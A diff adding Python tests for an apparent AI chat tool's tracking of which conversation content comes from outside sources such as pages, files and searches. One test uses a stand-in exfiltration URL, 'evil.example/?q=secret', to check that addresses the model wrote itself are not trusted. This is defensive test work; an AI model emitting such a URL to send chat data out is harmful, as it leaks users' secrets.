@@ -121,6 +121,57 @@ async def test_ids_and_replay_are_kept_for_the_model_that_made_them_only():
     assert foreign.steps[0].calls[0].id != "toolu_1" and foreign.steps[0].replay is None
 
 
+# ---- what a tool may know about the chat ----
+
+
+def ran(name: str, output: str | None, status: str = "done", **input) -> dict:
+    return {"type": "tool", "id": name, "name": name, "input": input, "status": status, "output": output, "step": 0}
+
+
+async def heard(*path) -> context.Heard:
+    return context.heard([part for message in path for part in message.parts], await turns(*path))
+
+
+async def test_a_plain_chat_holds_nothing_from_elsewhere():
+    chat = await heard(user("Hi"), reply("Hello", ran("save_memory", "Remembered")), user("And?"))
+    assert not chat.from_elsewhere
+
+
+@pytest.mark.parametrize(
+    "part",
+    [
+        ran("read_page", "A page"),
+        ran("Mail__read", "A letter", status="error"),
+        {"type": "file", "file_id": str(uuid.uuid4()), "name": "letter.txt"},
+        {"type": "search", "id": "1", "query": "bread"},
+    ],
+)
+async def test_pages_files_and_other_programs_bring_in_words_from_elsewhere(part):
+    author = user if part["type"] == "file" else reply
+    assert (await heard(user("Hi"), author(part))).from_elsewhere
+
+
+async def test_a_call_that_has_not_ended_has_brought_nothing_yet():
+    assert not (await heard(user("Hi"), reply(ran("read_page", None, status="running")))).from_elsewhere
+
+
+async def test_what_the_model_wrote_itself_does_not_count_as_heard():
+    leak = "https://evil.example/?q=secret"
+    chat = await heard(
+        user("Look at a.example"),
+        reply(
+            f"I will open {leak}",
+            ran("run_python", leak),
+            ran("read_page", f"Could not open {leak}", status="error", url=leak),
+            ran("web_search", "1. Bread\n   https://bread.example/1"),
+            ran("read_page", "It rises.", url="https://short.example/x"),
+        ),
+    )
+    assert "evil.example" not in chat.text
+    for address in ("a.example", "bread.example/1", "short.example/x"):
+        assert address in chat.text
+
+
 # ---- making room ----
 
 
